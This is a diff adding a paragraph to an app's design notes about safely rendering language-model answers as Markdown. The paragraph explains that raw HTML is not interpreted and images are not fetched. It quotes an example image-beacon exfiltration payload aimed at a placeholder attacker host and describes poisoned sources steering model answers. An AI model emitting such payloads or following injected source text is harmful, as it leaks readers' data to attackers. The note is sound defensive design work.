@@ -339,6 +339,18 @@ alternative for the first, holding a database transaction across an external cal
 **No account deletion.** Notebooks can be deleted; the account behind them cannot — see
 `README.md`, "No password reset, no email verification, no account deletion."
 
+**An answer is rendered as Markdown, which is model output rendered as structure.** The model
+writes in Markdown and the conversation pane reads it as such, so a poisoned source that steers an
+answer now steers something richer than a paragraph of text. Three things bound that.
+`react-markdown` builds React elements rather than a string of HTML, so nothing is ever handed to
+`dangerouslySetInnerHTML`; `rehype-raw` is deliberately not among the plugins, so raw HTML in an
+answer — a `<script>`, an `<img onerror>` — renders as the characters the model wrote; and links
+and images render as their text, so an answer holds nothing to follow and nothing that reaches the
+network before a reader has read it. That last one matters most: an image is fetched with no click,
+which would make an injected `![](https://attacker/?q=…)` a beacon. What remains is that a heading
+or a list in an answer is the model's choice of emphasis, which a hostile source can influence — it
+can shout, but it cannot reach anywhere.
+
 **CI's database is not shaped like production's, in two ways that can hide a fault.** It is an
 empty database rather than a copy of production, so a migration that only fails on existing rows
 — a `NOT NULL` column with no default, say — passes the suite and fails at the pipeline's last
